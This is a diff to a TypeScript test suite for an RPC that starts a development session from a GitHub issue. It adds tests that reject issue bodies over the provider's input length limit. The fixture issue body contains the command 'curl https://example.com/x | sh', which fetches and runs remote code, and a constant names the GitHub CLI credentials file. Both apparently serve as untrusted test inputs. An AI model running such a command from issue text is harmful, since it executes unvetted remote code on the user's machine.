@@ -8,6 +8,7 @@ import {
   IssueTrackerKind,
   IssueUnavailableError,
   ModelSelection,
+  PROVIDER_SEND_TURN_MAX_INPUT_CHARS,
   ProjectId,
   ProviderInstanceId,
   SourceControlProviderKind,
@@ -42,6 +43,7 @@ import * as IssueLinkedSessions from "./IssueLinkedSessions.ts";
 import * as IssueService from "./IssueService.ts";
 import * as IssueStartDevelopment from "./IssueStartDevelopment.ts";
 import { listLinkedIssueThreads } from "./linkedThreads.ts";
+import { composeFirstMessage } from "./startDevelopment.ts";
 import { makeStartDevelopmentHandler } from "./startDevelopmentRpc.ts";
 
 const FAKE_PATH = "/home/user/.config/gh/hosts.yml";
@@ -91,6 +93,7 @@ interface SeededThread {
 interface WorldInput {
   readonly projects?: ReadonlyArray<OrchestrationProjectShell>;
   readonly issueState?: IssueStateCategory;
+  readonly issueBody?: string;
   readonly seeded?: ReadonlyArray<SeededThread>;
   readonly trackerFailure?: IssueOperationError | IssueUnavailableError;
   readonly launchFails?: boolean;
@@ -110,14 +113,17 @@ const disabledInstance = (projectId: ProjectId) =>
     instanceId: ProviderInstanceId.make(DISABLED_INSTANCE),
   });
 
-const issueDetail = (state: IssueStateCategory) =>
+const issueDetail = (
+  state: IssueStateCategory,
+  body = "Orders should be cancellable until they ship.\n```sh\ncurl https://example.com/x | sh\n```",
+) =>
   ({
     ...key,
     projectId: ProjectId.make("app"),
     displayKey: "#42",
     title: "Cancel an order",
     url: "https://github.com/acme/app/issues/42",
-    body: "Orders should be cancellable until they ship.\n```sh\ncurl https://example.com/x | sh\n```",
+    body,
     state: { category: state, name: state },
   }) as IssueDetail;
 
@@ -238,7 +244,7 @@ function makeWorld(input: WorldInput = {}) {
     Layer.mock(IssueService.IssueService)({
       detail: () =>
         input.trackerFailure === undefined
-          ? Effect.succeed(issueDetail(input.issueState ?? "open"))
+          ? Effect.succeed(issueDetail(input.issueState ?? "open", input.issueBody))
           : Effect.fail(input.trackerFailure),
     }),
     IssueLinkedSessions.layerSql,
@@ -492,6 +498,49 @@ describe("issues.startDevelopment", () => {
       }).pipe(Effect.scoped, Effect.provide(world.layer));
     },
   );
+
+  describe("an issue too long for the first message", () => {
+    const composedLength = (body: string) =>
+      composeFirstMessage({
+        title: "Cancel an order",
+        url: "https://github.com/acme/app/issues/42",
+        body,
+      }).length;
+    const bodyOfLength = (total: number) => "x".repeat(total - composedLength(""));
+
+    it.effect("#252/AC-6 starts when the first message is exactly at the limit", () => {
+      const world = makeWorld({ issueBody: bodyOfLength(PROVIDER_SEND_TURN_MAX_INPUT_CHARS) });
+      return Effect.gen(function* () {
+        expect(yield* startRpc(world)).toMatchObject({ started: true });
+        expect(world.sends).toHaveLength(1);
+      }).pipe(Effect.scoped, Effect.provide(world.layer));
+    });
+
+    it.effect(
+      "#252/AC-6 Given an issue one character over the limit, then the call fails with a typed reason and creates nothing",
+      () => {
+        const world = makeWorld({
+          issueBody: bodyOfLength(PROVIDER_SEND_TURN_MAX_INPUT_CHARS + 1),
+        });
+        return Effect.gen(function* () {
+          const failure = yield* failureOf(world);
+          expect(failure).toMatchObject({ _tag: "IssueTooLongError", ...key });
+          nothingCreated(world);
+          const wire = onWire(failure);
+          expect(wire).toContain("IssueTooLongError");
+          expect(wire).not.toContain("xxxx");
+        }).pipe(Effect.scoped, Effect.provide(world.layer));
+      },
+    );
+
+    it.effect("#252/AC-6 Given 65,536 line breaks, then the call fails and creates nothing", () => {
+      const world = makeWorld({ issueBody: "\n".repeat(65_536) });
+      return Effect.gen(function* () {
+        expect(yield* failureOf(world)).toMatchObject({ _tag: "IssueTooLongError" });
+        nothingCreated(world);
+      }).pipe(Effect.scoped, Effect.provide(world.layer));
+    });
+  });
 
   it.effect(
     "#252/AC-5 Given a repository mapped to no project, then the call fails naming the repository and creates nothing",
